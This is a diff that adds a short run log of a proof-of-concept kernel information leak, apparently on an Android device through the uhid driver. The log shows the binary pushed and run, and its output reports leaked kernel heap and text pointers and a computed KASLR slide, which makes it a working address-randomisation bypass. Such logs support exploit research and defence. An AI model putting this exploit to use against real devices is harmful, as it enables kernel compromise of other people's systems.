@@ -1,0 +1,10 @@
+=== push ===
+builds/poc_leak_5.4: 1 file pushed, 0 skipped. 63.1 MB/s (25296 bytes in 0.000s)
+=== chmod ===
+=== run stdout/stderr ===
+waitq.next  = 0xffffff802ce49168  [OK: kernel heap pointer]
+uhid_device = 0xffffff802ce48000  [OK: page-aligned]
+worker.func = 0xffffffc01181bc94  [OK: kernel text pointer (CFI thunk)]
+slide       = 0x0000000000058000  [OK: 4KB aligned (vs CFI thunk)]
+slide(real) = 0x00000000009893c8  [vs LINKED_UHID_ADD_WORKER, not 2MB-aligned by design]
+=== exit=0 ===
